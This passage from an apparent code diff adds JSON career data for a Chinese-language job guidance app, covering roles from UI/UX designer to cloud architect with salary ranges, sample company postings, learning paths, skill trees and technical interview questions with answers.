+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "跨团队沟通协调",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "商业化与商业模式",
+            "type": "recommended",
+            "proficiency": "入门"
+          },
+          {
+            "name": "AI产品理解",
+            "type": "optional",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ],
+    "skills": [
+      {
+        "name": "需求分析",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "PRD撰写",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "数据分析",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "竞品分析",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "项目管理",
+        "importance": 4,
+        "courseId": null
+      }
+    ]
+  },
+  {
+    "id": "designer",
+    "icon": "🎨",
+    "title": "UI/UX设计师",
+    "desc": "负责界面与交互设计，提升用户体验",
+    "salary": "12k-30k",
+    "demand": "中",
+    "learningPath": [
+      "设计工具掌握",
+      "视觉设计基础",
+      "交互设计理论",
+      "用户研究",
+      "设计系统",
+      "前端与AI"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "UI/UX设计师",
+        "salary": "18k-38k·15薪",
+        "tags": [
+          "Figma精通",
+          "设计系统",
+          "交互设计",
+          "3年以上"
+        ],
+        "desc": "负责抖音/TikTok核心业务界面与交互体验设计"
+      },
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "腾讯",
+        "position": "视觉设计师",
+        "salary": "15k-30k·16薪",
+        "tags": [
+          "UI设计",
+          "运营设计",
+          "动效设计",
+          "品牌视觉"
+        ],
+        "desc": "负责微信品牌视觉和核心产品界面设计"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "阿里巴巴",
+        "position": "体验设计师",
+        "salary": "20k-40k·16薪",
+        "tags": [
+          "全链路设计",
+          "用户研究",
+          "服务设计",
+          "数据驱动"
+        ],
+        "desc": "负责淘宝/天猫购物体验全链路设计优化"
+      },
+      {
+        "category": "bonus",
+        "highlight": false,
+        "company": "小红书",
+        "position": "资深UI设计",
+        "salary": "18k-35k·14薪",
+        "tags": [
+          "社区设计",
+          "品牌调性",
+          "动效设计",
+          "3D/C4D加分"
+        ],
+        "desc": "负责小红书社区视觉风格和品牌设计调性"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "设计理论",
+        "difficulty": "medium",
+        "q": "UI设计和UX设计的区别是什么？",
+        "a": "UI(用户界面)关注视觉呈现：颜色、排版、图标、布局美观性；UX(用户体验)关注使用感受：用户流程、可用性、信息架构、满意度。UI是产品的\"颜值\"，UX是产品的\"性格\"。",
+        "link": "https://www.nngroup.com/articles/definition-user-experience/"
+      },
+      {
+        "category": "设计系统",
+        "difficulty": "medium",
+        "q": "什么是Design Token？有什么价值？",
+        "a": "Design Token是将设计决策(颜色/间距/字体/阴影)抽象为独立于平台的变量。价值：多平台(Web/iOS/Android)统一设计语言、快速主题切换(暗黑模式)、设计与开发对齐。",
+        "link": "https://m3.material.io/foundations/design-tokens/overview"
+      },
+      {
+        "category": "可用性",
+        "difficulty": "hard",
+        "q": "尼尔森十大可用性原则中最重要的3条？",
+        "a": "1.系统状态可见性(让用户知道发生了什么)；2.系统与现实匹配(说用户的语言)；3.用户可控与可撤销(给用户退路)。这些原则是用户体验评估的黄金标准。",
+        "link": "https://www.nngroup.com/articles/ten-usability-heuristics/"
+      },
+      {
+        "category": "实践",
+        "difficulty": "easy",
+        "q": "设计一个登录页需要考虑哪些要素？",
+        "a": "输入框清晰标注、密码可见切换、错误状态提示(实时验证)、登录按钮明确CTA、记住我/忘记密码辅助、第三方登录入口、移动端键盘适配。核心是降低登录摩擦。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "视觉设计",
+        "type": "core",
+        "children": [
+          {
+            "name": "Figma/Sketch",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "色彩与排版",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "插画与图标设计",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "动效设计(After Effects)",
+            "type": "optional",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "交互设计",
+        "type": "core",
+        "children": [
+          {
+            "name": "信息架构与流程设计",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "用户研究与可用性测试",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "原型交互(Protopie/Principle)",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "设计工程",
+        "type": "recommended",
+        "children": [
+          {
+            "name": "设计系统搭建",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "HTML/CSS基础",
+            "type": "recommended",
+            "proficiency": "入门"
+          },
+          {
+            "name": "AI设计工具应用",
+            "type": "optional",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ],
+    "skills": [
+      {
+        "name": "Figma/Sketch",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "交互设计",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "视觉设计",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "用户研究",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "设计系统",
+        "importance": 3,
+        "courseId": null
+      }
+    ]
+  },
+  {
+    "id": "embedded",
+    "icon": "🔧",
+    "title": "嵌入式工程师",
+    "desc": "开发嵌入式硬件与底层驱动系统",
+    "salary": "15k-35k",
+    "demand": "中",
+    "learningPath": [
+      "C语言深入",
+      "单片机开发",
+      "实时操作系统",
+      "Linux嵌入式",
+      "通信协议",
+      "汽车电子/物联网"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "大疆创新",
+        "position": "嵌入式软件工程师",
+        "salary": "20k-45k·15薪",
+        "tags": [
+          "STM32",
+          "FreeRTOS",
+          "Linux驱动",
+          "传感器算法"
+        ],
+        "desc": "负责无人机飞控系统嵌入式软件开发与优化"
+      },
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "华为",
+        "position": "嵌入式开发工程师",
+        "salary": "20k-45k·16薪",
+        "tags": [
+          "C/C++",
+          "Linux内核",
+          "ARM架构",
+          "驱动开发"
+        ],
+        "desc": "负责鸿蒙OS/HarmonyOS底层驱动与系统开发"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "蔚来/小鹏",
+        "position": "汽车电子嵌入式工程师",
+        "salary": "25k-50k·14薪",
+        "tags": [
+          "AutoSAR",
+          "CAN/LIN",
+          "功能安全",
+          "ISO26262"
+        ],
+        "desc": "负责智能座舱或自动驾驶域控制器嵌入式开发"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "小米",
+        "position": "IoT嵌入式工程师",
+        "salary": "18k-38k·14薪",
+        "tags": [
+          "ESP32/STM32",
+          "WiFi/BLE",
+          "MQTT",
+          "低功耗设计"
+        ],
+        "desc": "负责智能家居IoT设备嵌入式固件开发"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "C语言",
+        "difficulty": "medium",
+        "q": "volatile关键字在嵌入式中的作用？",
+        "a": "volatile告诉编译器不要优化该变量，每次从内存地址读取。在嵌入式中的关键应用：1.中断服务程序中修改的全局变量；2.硬件寄存器地址映射；3.多线程共享变量。",
+        "link": "https://en.cppreference.com/w/c/language/volatile"
+      },
+      {
+        "category": "RTOS",
+        "difficulty": "hard",
+        "q": "FreeRTOS中任务调度的原理？优先级反转如何解决？",
+        "a": "基于优先级抢占调度+时间片轮转(同优先级)。优先级反转：低优先级任务占有资源阻塞高优先级任务。解决：互斥信号量使用优先级继承机制(Priority Inheritance)，临时提升持有者优先级。",
+        "link": "https://www.freertos.org/Real-time-embedded-RTOS-mutexes.html"
+      },
+      {
+        "category": "通信",
+        "difficulty": "medium",
+        "q": "SPI和I2C的区别和应用场景？",
+        "a": "SPI：4线(CLK/MOSI/MISO/CS)、全双工、高速(数MHz~数十MHz)、无标准协议层，适合Flash/显示屏；I2C：2线(SCL/SDA)、半双工、较慢(标准100kHz)、有设备地址和应答机制，适合传感器/EEPROM。",
+        "link": "https://learn.sparkfun.com/tutorials/i2c"
+      },
+      {
+        "category": "Linux",
+        "difficulty": "hard",
+        "q": "Linux内核中字符设备驱动的注册流程？",
+        "a": "1.申请设备号(register_chrdev_region)；2.初始化cdev(cdev_init)；3.实现file_operations(read/write/ioctl)；4.添加cdev(cdev_add)；5.创建设备节点(class_create+device_create)。设备树中需定义compatible=\"xxx\"与驱动匹配。",
+        "link": "https://www.kernel.org/doc/html/latest/driver-api/driver-model/"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "编程与硬件",
+        "type": "core",
+        "children": [
+          {
+            "name": "C语言精通",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "STM32/ARM外设驱动",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "数据结构(嵌入式场景)",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "C++基础",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "系统与驱动",
+        "type": "core",
+        "children": [
+          {
+            "name": "FreeRTOS/RT-Thread",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Linux内核驱动开发",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "中断与DMA机制",
+            "type": "core",
+            "proficiency": "精通"
+          }
+        ]
+      },
+      {
+        "name": "通信与应用",
+        "type": "core",
+        "children": [
+          {
+            "name": "SPI/I2C/UART通信",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "WiFi/BLE蓝牙协议栈",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "MQTT/物联网协议",
+            "type": "recommended",
+            "proficiency": "入门"
+          },
+          {
+            "name": "CAN/LIN汽车总线",
+            "type": "optional",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ],
+    "skills": [
+      {
+        "name": "C/C++",
+        "importance": 5,
+        "courseId": "clang"
+      },
+      {
+        "name": "ARM/单片机",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "RTOS/驱动开发",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "电路/PCB设计",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "通信协议(I2C/SPI)",
+        "importance": 4,
+        "courseId": null
+      }
+    ]
+  },
+  {
+    "id": "bigdata",
+    "icon": "📊",
+    "title": "大数据工程师",
+    "desc": "搭建Hadoop/Spark平台，处理海量数据",
+    "salary": "20k-50k",
+    "demand": "高",
+    "learningPath": [
+      "编程语言与Linux",
+      "Hadoop生态",
+      "Spark核心",
+      "数据采集与流处理",
+      "数据仓库",
+      "数据治理与平台"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "大数据开发工程师",
+        "salary": "30k-60k·15薪",
+        "tags": [
+          "Spark/Flink",
+          "Hive/Hadoop",
+          "Java/Scala",
+          "数据仓库"
+        ],
+        "desc": "负责抖音海量数据处理平台和数据仓库建设"
+      },
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "阿里巴巴",
+        "position": "数据研发工程师",
+        "salary": "25k-55k·16薪",
+        "tags": [
+          "MaxCompute/Hadoop",
+          "数据建模",
+          "SQL精通",
+          "Python"
+        ],
+        "desc": "参与双11等大规模数据体系的建设和数据应用开发"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "美团",
+        "position": "大数据平台工程师",
+        "salary": "25k-50k·15薪",
+        "tags": [
+          "Spark调优",
+          "数据治理",
+          "实时计算",
+          "3年以上"
+        ],
+        "desc": "负责美团大数据平台建设和数据治理体系"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "快手",
+        "position": "实时计算工程师",
+        "salary": "25k-55k·16薪",
+        "tags": [
+          "Flink精通",
+          "Kafka",
+          "实时数仓",
+          "Java/Scala"
+        ],
+        "desc": "负责快手实时计算平台和实时数仓架构设计"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "Hadoop",
+        "difficulty": "medium",
+        "q": "HDFS的读写流程？NameNode和DataNode的作用？",
+        "a": "写流程：Client→NameNode(分配Block)→DataNode Pipeline(副本复制)；读流程：NameNode→返回Block位置→Client从最近DataNode读取。NameNode管理元数据，DataNode存储实际数据块。",
+        "link": "https://hadoop.apache.org/docs/stable/hadoop-project-dist/hadoop-hdfs/HdfsDesign.html"
+      },
+      {
+        "category": "Spark",
+        "difficulty": "hard",
+        "q": "Spark中宽依赖和窄依赖的区别？对Shuffle的影响？",
+        "a": "窄依赖(Narrow)：子RDD每个分区依赖父RDD固定分区(map/filter)，无需Shuffle；宽依赖(Wide)：子RDD一个分区依赖父RDD所有分区(reduceByKey/groupByKey)，触发Shuffle。宽依赖是Spark性能瓶颈来源。",
+        "link": "https://spark.apache.org/docs/latest/rdd-programming-guide.html#rdd-persistence"
+      },
+      {
+        "category": "Kafka",
+        "difficulty": "medium",
+        "q": "Kafka如何保证消息的Exactly-Once语义？",
+        "a": "幂等Producer(enable.idempotence=true)保证单分区不重复；事务Producer保证跨分区原子性写入；消费者端通过offset管理+业务幂等性设计实现端到端Exactly-Once。",
+        "link": "https://kafka.apache.org/documentation/#semantics"
+      },
+      {
+        "category": "Hive",
+        "difficulty": "easy",
+        "q": "Hive中order by、sort by、distribute by、cluster by的区别？",
+        "a": "order by：全局排序，单个Reducer，数据量大时OOM；sort by：每个Reducer内排序，需要distribute by指定分发列；cluster by = distribute by + sort by的简写。",
+        "link": "https://cwiki.apache.org/confluence/display/Hive/LanguageManual+SortBy"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "Hadoop生态",
+        "type": "core",
+        "children": [
+          {
+            "name": "HDFS分布式存储",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "YARN资源管理",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Hive数据仓库",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "HBase/NoSQL",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "计算引擎",
+        "type": "core",
+        "children": [
+          {
+            "name": "Spark Core/SQL",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "Flink实时计算",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Kafka消息队列",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "Spark Streaming",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "数据体系",
+        "type": "core",
+        "children": [
+          {
+            "name": "数据仓库建模(维度/星型)",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "ETL流程与数据质量",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "数据治理(Atlas/DataHub)",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ],
+    "skills": [
+      {
+        "name": "Hadoop/Spark",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Java/Scala",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "SQL/Hive",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "Kafka/Flink",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "数据仓库建模",
+        "importance": 4,
+        "courseId": null
+      }
+    ]
+  },
+  {
+    "id": "gamedev",
+    "icon": "🎮",
+    "title": "游戏开发引擎工程师",
+    "desc": "使用Unity/Unreal开发游戏逻辑与渲染",
+    "salary": "15k-35k",
+    "demand": "中",
+    "learningPath": [
+      "编程语言基础",
+      "引擎基础入门",
+      "游戏逻辑开发",
+      "渲染与图形学",
+      "性能优化",
+      "网络与联机"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "米哈游",
+        "position": "Unity引擎开发工程师",
+        "salary": "20k-45k·16薪",
+        "tags": [
+          "Unity精通",
+          "C#",
+          "Shader开发",
+          "渲染管线"
+        ],
+        "desc": "参与原神/崩坏系列客户端引擎开发与渲染优化"
+      },
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "网易",
+        "position": "游戏引擎工程师(Unreal)",
+        "salary": "20k-45k·16薪",
+        "tags": [
+          "UE5精通",
+          "C++",
+          "渲染技术",
+          "性能优化"
+        ],
+        "desc": "负责3A级游戏引擎功能开发和图形效果提升"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "腾讯",
+        "position": "高级游戏客户端开发",
+        "salary": "25k-55k·16薪",
+        "tags": [
+          "Unity/UE",
+          "热更新方案",
+          "战斗系统",
+          "AI行为树"
+        ],
+        "desc": "负责王者荣耀/和平精英等核心功能开发与架构优化"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "莉莉丝",
+        "position": "游戏开发工程师",
+        "salary": "20k-40k·15薪",
+        "tags": [
+          "Unity3D",
+          "战斗系统",
+          "工具链开发",
+          "性能调优"
+        ],
+        "desc": "负责SLG/卡牌类游戏客户端战斗系统和工具链开发"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "引擎",
+        "difficulty": "medium",
+        "q": "Unity中Update、FixedUpdate、LateUpdate的区别？",
+        "a": "Update每帧调用(非固定间隔，与帧率相关)，适合输入检测；FixedUpdate固定间隔调用(默认0.02s)，适合物理计算；LateUpdate所有Update执行后调用，适合相机跟随。",
+        "link": "https://docs.unity3d.com/Manual/ExecutionOrder.html"
+      },
+      {
+        "category": "渲染",
+        "difficulty": "hard",
+        "q": "前向渲染和延迟渲染的区别？",
+        "a": "前向渲染：每个物体逐个光照计算，适合少量光源，支持透明和MSAA；延迟渲染：光照计算与场景复杂度解耦，用GBuffer存储几何信息，适合大量动态光源，但不支持MSAA和半透明。",
+        "link": "https://learnopengl.com/Advanced-Lighting/Deferred-Shading"
+      },
+      {
+        "category": "优化",
+        "difficulty": "medium",
+        "q": "Draw Call是什么？如何减少？",
+        "a": "Draw Call是CPU告诉GPU渲染的命令，过多导致CPU瓶颈。减少方法：静态/动态合批、GPU Instancing、SRP Batcher(URP/HDRP)、图集打包减少材质切换。",
+        "link": "https://docs.unity3d.com/Manual/optimizing-draw-calls.html"
+      },
+      {
+        "category": "网络",
+        "difficulty": "hard",
+        "q": "状态同步和帧同步的区别和应用场景？",
+        "a": "状态同步：服务器广播状态变化，客户端插值表现，适合MMO/开放世界(延迟容忍度高)。帧同步：所有客户端执行相同的指令序列确定结果，对网络延迟极度敏感，适合MOBA/RTS(王者荣耀)。",
+        "link": "https://gafferongames.com/post/state_synchronization/"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "引擎开发",
+        "type": "core",
+        "children": [
+          {
+            "name": "Unity",
+            "type": "core",
+            "children": [
+              {
+                "name": "C#与Unity API",
+                "type": "core",
+                "proficiency": "精通"
+              },
+              {
+                "name": "动画系统与物理引擎",
+                "type": "core",
+                "proficiency": "熟练"
+              },
+              {
+                "name": "UI框架(UGUI/UI Toolkit)",
+                "type": "core",
+                "proficiency": "熟练"
+              }
+            ]
+          },
+          {
+            "name": "Unreal Engine",
+            "type": "recommended",
+            "children": [
+              {
+                "name": "C++与蓝图",
+                "type": "recommended",
+                "proficiency": "熟练"
+              },
+              {
+                "name": "Gameplay框架",
+                "type": "recommended",
+                "proficiency": "入门"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "name": "图形渲染",
+        "type": "core",
+        "children": [
+          {
+            "name": "Shader编程(HLSL/ShaderLab)",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "渲染管线与后处理",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "PBR与光照模型",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      },
+      {
+        "name": "系统开发",
+        "type": "core",
+        "children": [
+          {
+            "name": "性能分析与优化",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "网络联机与同步",
+            "type": "recommended",
+            "proficiency": "入门"
+          },
+          {
+            "name": "AI系统(行为树/导航)",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ],
+    "skills": [
+      {
+        "name": "Unity/Unreal",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "C#/C++",
+        "importance": 5,
+        "courseId": "clang"
+      },
+      {
+        "name": "Shader编程",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "游戏物理/渲染",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "性能优化",
+        "importance": 4,
+        "courseId": null
+      }
+    ]
+  },
+  {
+    "id": "architect",
+    "icon": "🏗️",
+    "title": "系统架构师",
+    "desc": "负责系统架构设计与技术选型，制定技术规范",
+    "salary": "35k-70k",
+    "demand": "高",
+    "skills": [
+      {
+        "name": "分布式架构设计",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "微服务/DDD",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "高并发/高可用",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "技术选型与评估",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "多语言(Java/Go/C++)",
+        "importance": 4,
+        "courseId": "clang"
+      }
+    ],
+    "learningPath": [
+      "扎实的编程基础",
+      "分布式系统理论",
+      "架构模式积累",
+      "高并发实战",
+      "技术管理能力",
+      "行业深耕"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "字节跳动",
+        "position": "资深架构师",
+        "salary": "50k-80k·15薪",
+        "tags": [
+          "分布式架构",
+          "高并发",
+          "8年以上",
+          "技术规划"
+        ],
+        "desc": "负责抖音/TikTok核心系统架构设计与技术演进"
+      },
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "阿里巴巴",
+        "position": "技术专家P8/P9",
+        "salary": "45k-80k·16薪",
+        "tags": [
+          "Java精通",
+          "中间件设计",
+          "大规模系统",
+          "开源贡献"
+        ],
+        "desc": "负责淘宝/天猫核心交易链路架构设计与治理"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "腾讯",
+        "position": "T10+架构师",
+        "salary": "50k-90k·16薪",
+        "tags": [
+          "C++/Go",
+          "IM/社交架构",
+          "海量用户",
+          "技术影响力"
+        ],
+        "desc": "负责微信/QQ底层架构设计与技术方向规划"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "美团",
+        "position": "首席架构师",
+        "salary": "60k-100k·15薪",
+        "tags": [
+          "LBS/外卖电商",
+          "领域建模",
+          "技术委员会",
+          "10年以上"
+        ],
+        "desc": "负责美团整体技术架构规划和核心系统设计"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "架构设计",
+        "difficulty": "hard",
+        "q": "如何设计一个支持亿级用户的IM系统？",
+        "a": "1.接入层：LVS+反向代理做负载均衡；2.连接层：长连接网关(Netty)；3.业务层：消息路由、离线推送、群聊扩散写；4.存储层：消息落库(MySQL分库分表)、媒体文件(OSS/CDN)。",
+        "link": ""
+      },
+      {
+        "category": "分布式",
+        "difficulty": "hard",
+        "q": "CAP理论在真实系统中的取舍？以电商下单为例。",
+        "a": "下单需要强一致性，选择CP。库存扣减用Redis Lua脚本原子操作，订单落库用分布式事务(Seata/TCC)。极端情况排队/降级而非直接报错。",
+        "link": ""
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "架构设计",
+        "type": "core",
+        "children": [
+          {
+            "name": "分布式系统",
+            "type": "core",
+            "children": [
+              {
+                "name": "CAP理论与分布式一致性",
+                "type": "core",
+                "proficiency": "精通"
+              },
+              {
+                "name": "微服务与DDD",
+                "type": "core",
+                "proficiency": "精通"
+              },
+              {
+                "name": "消息驱动架构",
+                "type": "core",
+                "proficiency": "熟练"
+              }
+            ]
+          },
+          {
+            "name": "高可用架构",
+            "type": "core",
+            "children": [
+              {
+                "name": "容灾与多活",
+                "type": "core",
+                "proficiency": "熟练"
+              },
+              {
+                "name": "限流降级熔断",
+                "type": "core",
+                "proficiency": "精通"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "name": "技术栈广度",
+        "type": "core",
+        "children": [
+          {
+            "name": "多语言(Java/Go/C++)",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "中间件深度",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "云原生(K8s/ServiceMesh)",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "技术管理",
+        "type": "core",
+        "children": [
+          {
+            "name": "技术规划与评审",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "跨团队协作",
+            "type": "recommended",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "技术债务治理",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "cloudarchitect",
+    "icon": "☁️",
+    "title": "云架构师",
+    "desc": "设计云原生架构，负责云平台技术方案与迁移",
+    "salary": "30k-60k",
+    "demand": "高",
+    "skills": [
+      {
+        "name": "AWS/Azure/GCP",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Kubernetes",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "Terraform/IaC",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "云安全",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "成本优化(FinOps)",
+        "importance": 3,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "云计算基础",
+      "Kubernetes深入",
+      "基础设施即代码IaC",
+      "云安全与合规",
+      "FinOps成本优化"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "AWS/阿里云",
+        "position": "解决方案架构师",
+        "salary": "35k-65k·15薪",
+        "tags": [
+          "云原生",
+          "K8s",
+          "微服务迁移",
+          "5年以上"
+        ],
+        "desc": "负责企业级客户云架构设计与迁移方案"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "字节跳动",
+        "position": "云平台架构师",
+        "salary": "40k-70k·15薪",
+        "tags": [
+          "混合云",
+          "大规模K8s",
+          "成本优化",
+          "Go"
+        ],
+        "desc": "负责字节跳动全球云基础设施架构设计"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "K8s",
+        "difficulty": "hard",
+        "q": "Kubernetes的调度机制是怎样的？",
+        "a": "Scheduler通过Informer监听未调度Pod，经过预选(Predicate过滤节点)和优选(Priority打分)两个阶段选出最佳节点。可自定义调度器实现特定策略(如GPU拓扑感知、成本优先)。",
+        "link": "https://kubernetes.io/docs/concepts/scheduling-eviction/"
+      },
+      {
+        "category": "云原生",
+        "difficulty": "medium",
+        "q": "解释Service Mesh(Istio)的架构和价值？",
+        "a": "数据面(Envoy sidecar)透明拦截流量；控制面(Istiod)管理配置下发。价值：流量管理(灰度/熔断)、可观测性(分布式追踪)、安全(mTLS)。适合大规模微服务治理。",
+        "link": "https://istio.io/latest/docs/ops/deployment/architecture/"
+      }
+    ],
+    "skillTree": [
+      {
+        "name": "云平台",
+        "type": "core",
+        "children": [
+          {
+            "name": "AWS/Azure/GCP",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "阿里云/腾讯云",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "容器编排",
+        "type": "core",
+        "children": [
+          {
+            "name": "Kubernetes",
+            "type": "core",
+            "proficiency": "精通"
+          },
+          {
+            "name": "Service Mesh",
+            "type": "recommended",
+            "proficiency": "熟练"
+          }
+        ]
+      },
+      {
+        "name": "IaC与自动化",
+        "type": "core",
+        "children": [
+          {
+            "name": "Terraform",
+            "type": "core",
+            "proficiency": "熟练"
+          },
+          {
+            "name": "GitOps(ArgoCD)",
+            "type": "recommended",
+            "proficiency": "入门"
+          }
+        ]
+      }
+    ]
+  },
+  {
+    "id": "solutionarchitect",
+    "icon": "🎯",
+    "title": "解决方案架构师",
+    "desc": "客户需求分析与技术方案设计，连接业务与技术",
+    "salary": "30k-55k",
+    "demand": "高",
+    "skills": [
+      {
+        "name": "技术方案设计",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "需求分析",
+        "importance": 5,
+        "courseId": null
+      },
+      {
+        "name": "云计算/AI/大数据",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "PPT/文档能力",
+        "importance": 4,
+        "courseId": null
+      },
+      {
+        "name": "行业知识",
+        "importance": 4,
+        "courseId": null
+      }
+    ],
+    "learningPath": [
+      "技术广度积累",
+      "行业知识",
+      "方案设计方法",
+      "沟通与售前"
+    ],
+    "requirements": [
+      {
+        "category": "tech",
+        "highlight": true,
+        "company": "微软/阿里云",
+        "position": "解决方案架构师",
+        "salary": "35k-60k·15薪",
+        "tags": [
+          "云原生",
+          "AI/ML",
+          "客户方案",
+          "英语流利"
+        ],
+        "desc": "负责企业客户数字化转型方案设计与落地"
+      },
+      {
+        "category": "tech",
+        "highlight": false,
+        "company": "华为",
+        "position": "ICT解决方案架构师",
+        "salary": "25k-50k·16薪",
+        "tags": [
+          "5G/云",
+          "政企经验",
+          "方案编写",
+          "技术宣讲"
+        ],
+        "desc": "负责政企客户ICT解决方案设计"
+      }
+    ],
+    "interviewQuestions": [
+      {
+        "category": "方案",
+        "difficulty": "medium",
+        "q": "如何为一个传统制造企业设计数字化转型方案？",
